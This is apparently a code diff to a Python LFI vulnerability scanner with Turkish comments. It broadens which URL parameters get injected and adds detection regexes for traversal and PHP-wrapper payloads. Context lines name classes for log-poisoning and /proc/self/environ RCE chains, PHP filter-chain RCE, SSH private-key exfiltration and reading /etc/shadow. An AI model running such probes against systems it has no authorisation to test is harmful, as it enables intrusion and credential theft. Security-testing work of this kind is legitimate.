@@ -84,7 +84,35 @@ _LFI_PARAMS = [
     "f", "pg", "content", "template", "view", "load",
     "lang", "language", "locale", "module", "section",
     "read", "fetch", "show", "display", "folder", "dir",
+    "filename", "filepath", "file_name", "file_path", "download", "attachment",
+    "inc", "conf", "config", "layout", "style", "theme", "report", "pdf",
 ]
+
+# Adı listede olmasa da DEĞERİ dosya yolu gibi görünen parametre de bir LFI adayıdır
+# (ör. ?id=report.pdf, ?r=docs/a.txt). Eskiden yalnız ad eşleşmesine bakılıyordu →
+# farklı adlı dosya-okuyan parametreler hiç denenmiyordu. http(s) URL'leri hariç
+# (o yüzey SSRF/open-redirect tarayıcılarına aittir).
+_FILE_LIKE_VALUE_RE = re.compile(r"(?i)^(?!https?:)(?:.*[/\\].*|[\w.-]+\.[a-z][a-z0-9]{1,4})$")
+
+# Enjekte edilen değerin hangi parametrede olduğunu bulmak için LFI payload izleri.
+_LFI_VALUE_MARK_RE = re.compile(
+    r"(?i)(\.\./|\.\.%2f|%2e%2e|^/|php://|file:|expect:|data:|zip:|phar:|%00|/proc/|/etc/|[a-z]:\\)"
+)
+
+
+def _is_lfi_candidate(name: str, value: str) -> bool:
+    return name.lower() in _LFI_PARAMS or bool(value and _FILE_LIKE_VALUE_RE.match(value))
+
+
+def _lfi_param_from_url(url: str) -> str:
+    """Bulgu URL'sinden enjekte edilen parametre adını çıkar (rapor 'param' alanı)."""
+    try:
+        for k, v in parse_qsl(urlparse(str(url)).query, keep_blank_values=True):
+            if _LFI_VALUE_MARK_RE.search(v or ""):
+                return k
+    except Exception:
+        pass
+    return ""
 
 _SENSITIVE_FILES = [
     "/etc/passwd", "/etc/shadow", "/etc/hosts", "/etc/hostname",
@@ -238,7 +266,7 @@ def _inject_lfi(base_url: str, value: str) -> List[str]:
     qs_pairs = urllib.parse.parse_qsl(parsed.query, keep_blank_values=True)
     urls     = []
     for k, v in qs_pairs:
-        if k.lower() in _LFI_PARAMS:
+        if _is_lfi_candidate(k, v):
             new = [(pk, value if pk == k else pv) for pk, pv in qs_pairs]
             urls.append(urllib.parse.urlunparse(parsed._replace(query=urllib.parse.urlencode(new))))
     if not urls:
@@ -250,10 +278,22 @@ def _inject_lfi(base_url: str, value: str) -> List[str]:
     return urls
 
 
+class _LFIProberBase(BaseScanner):
+    """LFI prober'larının ortak tabanı: bulgu URL'si enjekte edilmiş PoC URL'sidir;
+    rapordaki ``param`` alanı eskiden hep boştu → URL'den türetilir."""
+
+    def report_finding(self, **kw):  # type: ignore[override]
+        if not kw.get("param"):
+            p = _lfi_param_from_url(kw.get("url", ""))
+            if p:
+                kw["param"] = p
+        return super().report_finding(**kw)
+
+
 # ===========================================================================
 # 1. LFIDirectoryTraversalProber
 # ===========================================================================
-class LFIDirectoryTraversalProber(BaseScanner):
+class LFIDirectoryTraversalProber(_LFIProberBase):
     """
     Temel LFI / directory traversal: ../ varyantlari + PHP wrapper + null byte.
     """
@@ -347,7 +387,7 @@ class LFIDirectoryTraversalProber(BaseScanner):
 # ===========================================================================
 # 2. LFILogPoisoningChain
 # ===========================================================================
-class LFILogPoisoningChain(BaseScanner):
+class LFILogPoisoningChain(_LFIProberBase):
     """
     LFI -> Log Poisoning -> RCE zinciri:
     1. Webshell'i User-Agent ile log dosyasina yaz
@@ -417,7 +457,7 @@ class LFILogPoisoningChain(BaseScanner):
 # ===========================================================================
 # 3. LFIProcEnvironRCE
 # ===========================================================================
-class LFIProcEnvironRCE(BaseScanner):
+class LFIProcEnvironRCE(_LFIProberBase):
     """
     /proc/self/environ RCE:
     Inject webshell into HTTP_USER_AGENT env var, then include /proc/self/environ via LFI.
@@ -468,7 +508,7 @@ class LFIProcEnvironRCE(BaseScanner):
 # ===========================================================================
 # 4. LFIPHPFilterChain
 # ===========================================================================
-class LFIPHPFilterChain(BaseScanner):
+class LFIPHPFilterChain(_LFIProberBase):
     """
     PHP filter chain RCE:
     Zincirli iconv + base64 filtreler ile arbitrary PHP kodu calistirma.
@@ -511,7 +551,7 @@ class LFIPHPFilterChain(BaseScanner):
 # ===========================================================================
 # 5. LFISSHKeyReader
 # ===========================================================================
-class LFISSHKeyReader(BaseScanner):
+class LFISSHKeyReader(_LFIProberBase):
     """
     LFI -> SSH private key exfiltration:
     Hedef: ~/.ssh/id_rsa, ~/.ssh/id_ed25519, /root/.ssh/authorized_keys
@@ -562,7 +602,7 @@ class LFISSHKeyReader(BaseScanner):
 # ===========================================================================
 # 6. LogPoisoningProber
 # ===========================================================================
-class LogPoisoningProber(BaseScanner):
+class LogPoisoningProber(_LFIProberBase):
     """
     LFI log poisoning prober (standalone):
     1. PHP kodunu User-Agent header'ina inject et.
@@ -629,7 +669,7 @@ class LogPoisoningProber(BaseScanner):
 # ===========================================================================
 # 7. PHPWrapperProber
 # ===========================================================================
-class PHPWrapperProber(BaseScanner):
+class PHPWrapperProber(_LFIProberBase):
     """
     PHP wrapper prober:
     - php://filter ile base64 kaynak kod sizintisi (source disclosure)
@@ -819,7 +859,7 @@ class PHPWrapperProber(BaseScanner):
 # ===========================================================================
 # LFIScanner — Orchestrator
 # ===========================================================================
-class LFIScanner(BaseScanner):
+class LFIScanner(_LFIProberBase):
     """
     LFI orchestrator:
     Traversal -> LogPoison -> ProcEnviron -> PHPFilterChain -> SSHKey
